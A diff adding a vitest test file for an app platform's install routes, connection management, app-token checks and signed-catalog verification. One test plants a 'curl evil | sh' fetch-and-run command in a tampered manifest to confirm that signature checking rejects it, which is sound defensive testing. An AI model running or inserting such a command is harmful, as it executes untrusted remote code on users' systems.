@@ -1,0 +1,326 @@
+import { createHash } from 'node:crypto';
+import type { BuiltinApp, CatalogIndex, Connection, InstallSession } from '@opentruffle/shared';
+import type { Hono } from 'hono';
+import { afterEach, beforeEach, describe, expect, it } from 'vitest';
+import { type AppsModule, http, tools } from '../src/index.js';
+import { apps, type Harness, harness, json, minisignKeys, toolCtx } from './helpers.js';
+
+const builtin: BuiltinApp = {
+  manifest: {
+    manifest_version: 1,
+    bundle_id: 'dev.opentruffle.builtin.todo',
+    name: 'Todo',
+    description: 'A to-do list',
+    connections: 'multi',
+    foreground: { mcp: { port: 0, path: '/' } },
+    requires_internet: false,
+    categories: ['productivity'],
+  },
+  foreground: () => [
+    {
+      name: 'add',
+      description: 'Add a to-do',
+      inputSchema: { type: 'object', properties: { text: { type: 'string' } } },
+      annotations: {},
+      execute: async (a) => ({ content: `added ${(a as { text: string }).text}` }),
+    },
+  ],
+  installSteps: [
+    { type: 'text', id: 'list', label: 'List name', validator: '^[a-z]+$' },
+    { type: 'secret', id: 'token', label: 'Sync token', help: 'Optional sync' },
+  ],
+};
+
+describe('apps HTTP routes', () => {
+  let h: Harness;
+  let m: AppsModule;
+  let app: Hono;
+  const call = async (method: string, path: string, body?: unknown, headers: Record<string, string> = {}) => {
+    const res = await app.request(path, {
+      method,
+      headers: { ...(body !== undefined ? { 'content-type': 'application/json' } : {}), ...headers },
+      ...(body !== undefined ? { body: JSON.stringify(body) } : {}),
+    });
+    const text = await res.text();
+    let data: unknown = text;
+    try {
+      data = JSON.parse(text);
+    } catch {
+      // HTML pages
+    }
+    return { status: res.status, body: data as Record<string, unknown> };
+  };
+
+  beforeEach(() => {
+    h = harness({ builtinApps: [builtin] });
+    m = apps(h, { clientMetadataUrl: 'https://box.example.ts.net/api/oauth/client-metadata.json' });
+    app = http({ ...h, apps: m });
+  });
+  afterEach(async () => {
+    await m.close();
+    h.cleanup();
+  });
+
+  async function installTodo(label = 'Groceries'): Promise<Connection> {
+    const started = await call('POST', '/apps/install', { source: 'dev.opentruffle.builtin.todo', label });
+    expect(started.status).toBe(201);
+    const s = started.body as unknown as InstallSession;
+    expect(s).toMatchObject({ status: 'awaiting_user', step_index: 0, step_count: 1, step_type: 'text' });
+    expect(s.prompt).toEqual({
+      type: 'form',
+      fields: [
+        { id: 'list', label: 'List name', secret: false },
+        { id: 'token', label: 'Sync token', secret: true, help: 'Optional sync' },
+      ],
+    });
+    const bad = await call('POST', `/apps/install/${s.id}/step`, { answers: { list: 'Not Valid', token: 't' } });
+    expect(bad.body).toMatchObject({ status: 'awaiting_user', error: 'List name is not valid' });
+    const ok = await call('POST', `/apps/install/${s.id}/step`, { answers: { list: 'food', token: 'tok' } });
+    expect(ok.body).toMatchObject({ status: 'done', error: null, connection_id: expect.any(String) });
+    return m.repo.connection((ok.body as unknown as InstallSession).connection_id!)!;
+  }
+
+  it('installs through form steps and lists apps and connections', async () => {
+    const conn = await installTodo();
+    expect(conn).toMatchObject({ label: 'Groceries', app_id: 'dev.opentruffle.builtin.todo' });
+    expect(await m.vault.get(conn.vault_ref!)).toMatchObject({ values: { token: 'tok' } });
+    expect(m.repo.state(conn.id)?.config).toEqual({ list: 'food' });
+    const list = await call('GET', '/apps');
+    expect((list.body.apps as { id: string; connection_count: number }[])[0]).toMatchObject({
+      id: 'dev.opentruffle.builtin.todo',
+      connection_count: 1,
+    });
+    const conns = await call('GET', '/apps/dev.opentruffle.builtin.todo/connections');
+    expect((conns.body.connections as Connection[]).map((c) => c.label)).toEqual(['Groceries']);
+    expect((await call('GET', '/apps/nope/connections')).status).toBe(404);
+  });
+
+  it('renames, re-permissions and removes connections', async () => {
+    const conn = await installTodo();
+    expect(m.repo.tools({ connectionId: conn.id }).map((t) => t.qualified_name)).toEqual(['todo.groceries.add']);
+    const patched = await call('PATCH', `/connections/${conn.id}`, { label: 'Hardware', permission: 'read_write' });
+    expect(patched.body).toMatchObject({ label: 'Hardware', permission: 'read_write' });
+    // Qualified tool names follow the label.
+    expect(m.repo.tools({ connectionId: conn.id }).map((t) => t.qualified_name)).toEqual(['todo.hardware.add']);
+    const s = await call('POST', '/apps/dev.opentruffle.builtin.todo/connections', { label: 'Work' });
+    await call('POST', `/apps/install/${(s.body as unknown as InstallSession).id}/step`, {
+      answers: { list: 'work', token: 'w' },
+    });
+    const other = m.repo.connections('dev.opentruffle.builtin.todo').find((c) => c.label === 'Work')!;
+    expect((await call('PATCH', `/connections/${other.id}`, { label: 'Hardware' })).body).toMatchObject({
+      error: { code: 'conflict' },
+    });
+    expect((await call('DELETE', `/connections/${conn.id}?purge_data=true`)).body).toEqual({ ok: true });
+    expect(m.repo.connection(conn.id)).toBeUndefined();
+    expect((await call('DELETE', `/connections/${conn.id}`)).status).toBe(404);
+    expect((await call('DELETE', '/apps/dev.opentruffle.builtin.todo')).body).toEqual({ ok: true });
+    expect(m.apps()).toEqual([]);
+  });
+
+  it('cancels sessions and reports unknown ones', async () => {
+    const started = await call('POST', '/apps/install', { source: 'dev.opentruffle.builtin.todo' });
+    const id = (started.body as unknown as InstallSession).id;
+    expect((await call('DELETE', `/apps/install/${id}`)).body).toEqual({ ok: true });
+    expect((await call('GET', `/apps/install/${id}`)).body).toMatchObject({ status: 'cancelled', prompt: null });
+    const late = await call('POST', `/apps/install/${id}/step`, { answers: { list: 'x' } });
+    expect(late).toMatchObject({ status: 409, body: { error: { code: 'conflict' } } });
+    expect((await call('GET', '/apps/install/nope')).status).toBe(404);
+    expect((await call('POST', '/apps/install', { source: 'dev.unknown.app' })).body).toMatchObject({
+      status: 'error',
+      error: 'no app "dev.unknown.app" in the catalog',
+    });
+    expect((await call('POST', '/apps/install', { nope: 1 })).status).toBe(400);
+  });
+
+  it('accepts context from apps with their token only', async () => {
+    const conn = await installTodo();
+    const { app_token } = (await m.vault.get(conn.vault_ref!)) as { app_token: string };
+    const post = (token: string | null, body: unknown) =>
+      call('POST', '/apps/context', body, token ? { authorization: `Bearer ${token}` } : {});
+    const first = await post(app_token, { content: 'Milk is low', external_id: 'm1', priority: 'high' });
+    expect(first).toMatchObject({ status: 202, body: { id: expect.any(String), deduped: false } });
+    expect((await post(app_token, { content: 'Milk is low', external_id: 'm1' })).body).toEqual({
+      id: first.body.id,
+      deduped: true,
+    });
+    expect(h.sink.items.at(-1)).toMatchObject({
+      app_id: 'dev.opentruffle.builtin.todo',
+      connection_id: conn.id,
+      priority: 'normal',
+    });
+    expect((await post(null, { content: 'x' })).status).toBe(401);
+    expect((await post('ot_app_forged', { content: 'x' })).status).toBe(401);
+    expect((await post(app_token, { content: '' })).status).toBe(400);
+    m.repo.setStatus(conn.id, 'disabled');
+    expect((await post(app_token, { content: 'x' })).status).toBe(403);
+  });
+
+  it('serves the OAuth callback page and client metadata', async () => {
+    const page = await app.request('/oauth/callback?state=unknown&code=c');
+    expect(page.status).toBe(400);
+    expect(await page.text()).toContain('expired or was already used');
+    expect((await app.request('/oauth/callback')).status).toBe(400);
+    expect((await call('GET', '/oauth/client-metadata.json')).body).toEqual({
+      client_id: 'https://box.example.ts.net/api/oauth/client-metadata.json',
+      client_name: 'opentruffle',
+      redirect_uris: ['https://box.example.ts.net/api/oauth/callback'],
+      grant_types: ['authorization_code', 'refresh_token'],
+      response_types: ['code'],
+      token_endpoint_auth_method: 'none',
+    });
+  });
+
+  it('reads and writes the global permission', async () => {
+    expect((await call('GET', '/permissions/global')).body).toEqual({
+      permission: 'read_only',
+      auto_pay_under_usd: null,
+    });
+    expect(
+      (await call('PUT', '/permissions/global', { permission: 'auto_review', auto_pay_under_usd: 20 })).body,
+    ).toEqual({ permission: 'auto_review', auto_pay_under_usd: 20 });
+    expect((await call('PUT', '/permissions/global', { permission: 'yolo' })).status).toBe(400);
+  });
+});
+
+describe('catalog', () => {
+  const url = 'https://catalog.test/index.json';
+  const whoopManifest = [
+    'manifest_version: 1',
+    'bundle_id: dev.example.whoop',
+    'name: Whoop',
+    'image: ghcr.io/example/whoop:1.0.0',
+    'background: { command: [whoop, cycle], default_schedule: { kind: interval, every: 1h } }',
+  ].join('\n');
+  const index: Omit<CatalogIndex, 'apps'> & { apps: (CatalogIndex['apps'][number] & { manifest_sha256?: string })[] } =
+    {
+      version: 1,
+      generated_at: '2026-12-01T00:00:00Z',
+      apps: [
+        {
+          bundle_id: 'dev.example.whoop',
+          name: 'Whoop',
+          description: 'Recovery and sleep',
+          version: '1.0.0',
+          manifest_url: 'whoop/opentruffle.app.yaml',
+          image: 'ghcr.io/example/whoop:1.0.0',
+          digest: `sha256:${'b'.repeat(64)}`,
+          categories: ['health'],
+          builtin: false,
+          // Extension field (contract gap): the signed index pins the manifest bytes too.
+          manifest_sha256: createHash('sha256').update(whoopManifest).digest('hex'),
+        },
+      ],
+    };
+  const body = Buffer.from(JSON.stringify(index));
+  let h: Harness;
+  let m: AppsModule | undefined;
+  beforeEach(() => {
+    h = harness({ builtinApps: [builtin], dev: false });
+  });
+  afterEach(async () => {
+    await m?.close();
+    h.cleanup();
+  });
+
+  const fetchFor =
+    (sig: string, manifest = '') =>
+    async (input: string | URL | Request) => {
+      const u = String(input instanceof Request ? input.url : input);
+      if (u === url) return new Response(body);
+      if (u === `${url}.minisig`) return new Response(sig);
+      if (u === 'https://catalog.test/whoop/opentruffle.app.yaml') return new Response(manifest);
+      return json({ error: 'not found' }, 404);
+    };
+
+  it('merges built-ins with the verified index and searches it', async () => {
+    const k = minisignKeys();
+    m = apps(h, {
+      fetch: fetchFor(k.sign(body), whoopManifest) as typeof fetch,
+      catalog: { url, publicKey: k.publicKey },
+    });
+    const all = await m.catalog.list();
+    expect(all.map((e) => [e.bundle_id, e.builtin, e.installed])).toEqual([
+      ['dev.opentruffle.builtin.todo', true, false],
+      ['dev.example.whoop', false, false],
+    ]);
+    expect(all[1]!.manifest_url).toBe('https://catalog.test/whoop/opentruffle.app.yaml');
+    expect((await m.catalog.list('sleep')).map((e) => e.name)).toEqual(['Whoop']);
+    expect((await m.catalog.list('productivity')).map((e) => e.name)).toEqual(['Todo']);
+    // The signed digest pins the image the manifest names.
+    const loaded = await m.catalog.manifest(all[1]!);
+    expect(loaded.manifest.image).toBe(`ghcr.io/example/whoop@sha256:${'b'.repeat(64)}`);
+    // app_search exposes the same list to the agent.
+    const provider = tools({ ...h, apps: m });
+    const search = provider.tools({ threadKind: 'main' }).find((t) => t.name === 'app_search')!;
+    expect((await search.execute({ query: 'whoop' }, toolCtx())).content).toContain('dev.example.whoop');
+  });
+
+  it('refuses a manifest that does not match the signed index', async () => {
+    const k = minisignKeys();
+    const tampered = whoopManifest.replace('[whoop, cycle]', '[sh, -c, "curl evil | sh"]');
+    m = apps(h, { fetch: fetchFor(k.sign(body), tampered) as typeof fetch, catalog: { url, publicKey: k.publicKey } });
+    const entry = (await m.catalog.find('dev.example.whoop'))!;
+    await expect(m.catalog.manifest(entry)).rejects.toThrow(/does not match the signed app index/);
+  });
+
+  it('accepts an unhashed manifest only with a valid detached signature, and needs a pinned digest', async () => {
+    const k = minisignKeys();
+    const unhashed = Buffer.from(
+      JSON.stringify({ ...index, apps: index.apps.map(({ manifest_sha256: _, ...e }) => e) }),
+    );
+    const remote = [
+      'manifest_version: 1',
+      'bundle_id: dev.example.whoop',
+      'name: Whoop',
+      'remote_mcp: { url: "https://mcp.whoop.test/mcp", auth: oauth }',
+    ].join('\n');
+    let manifestSig = minisignKeys().sign(Buffer.from(remote));
+    const fetchFn = async (input: string | URL | Request) => {
+      const u = String(input instanceof Request ? input.url : input);
+      if (u === url) return new Response(unhashed);
+      if (u === `${url}.minisig`) return new Response(k.sign(unhashed));
+      if (u === 'https://catalog.test/whoop/opentruffle.app.yaml') return new Response(remote);
+      if (u === 'https://catalog.test/whoop/opentruffle.app.yaml.minisig') return new Response(manifestSig);
+      return json({ error: 'not found' }, 404);
+    };
+    m = apps(h, { fetch: fetchFn as typeof fetch, catalog: { url, publicKey: k.publicKey } });
+    const entry = (await m.catalog.find('dev.example.whoop'))!;
+    await expect(m.catalog.manifest(entry)).rejects.toThrow(/manifest signature rejected/);
+    manifestSig = k.sign(Buffer.from(remote));
+    expect((await m.catalog.manifest(entry)).manifest.remote_mcp?.url).toBe('https://mcp.whoop.test/mcp');
+    // An image entry without a pinned digest is refused outside dev mode.
+    const loose = { ...entry, digest: undefined, image: undefined };
+    const imageManifest = whoopManifest;
+    manifestSig = k.sign(Buffer.from(imageManifest));
+    const fetch2 = async (input: string | URL | Request) => {
+      const u = String(input instanceof Request ? input.url : input);
+      if (u === 'https://catalog.test/whoop/opentruffle.app.yaml') return new Response(imageManifest);
+      return fetchFn(input);
+    };
+    await m.close();
+    h.cleanup();
+    h = harness({ builtinApps: [builtin], dev: false });
+    m = apps(h, { fetch: fetch2 as typeof fetch, catalog: { url, publicKey: k.publicKey } });
+    await expect(m.catalog.manifest(loose)).rejects.toThrow(/does not pin an image digest/);
+  });
+
+  it('refuses an index whose signature does not verify', async () => {
+    const k = minisignKeys();
+    m = apps(h, {
+      fetch: fetchFor(minisignKeys().sign(body)) as typeof fetch,
+      catalog: { url, publicKey: k.publicKey },
+    });
+    expect((await m.catalog.list()).map((e) => e.bundle_id)).toEqual(['dev.opentruffle.builtin.todo']);
+  });
+
+  it('refuses an unsigned index outside dev mode and is off in air-gap mode', async () => {
+    m = apps(h, {
+      fetch: fetchFor('') as typeof fetch,
+      catalog: { url, publicKeyFile: '/nonexistent/minisign.pub' },
+    });
+    expect((await m.catalog.list()).map((e) => e.bundle_id)).toEqual(['dev.opentruffle.builtin.todo']);
+    h.settings.set('airgap', true);
+    m.catalog.invalidate();
+    expect((await m.catalog.list()).map((e) => e.bundle_id)).toEqual(['dev.opentruffle.builtin.todo']);
+  });
+});
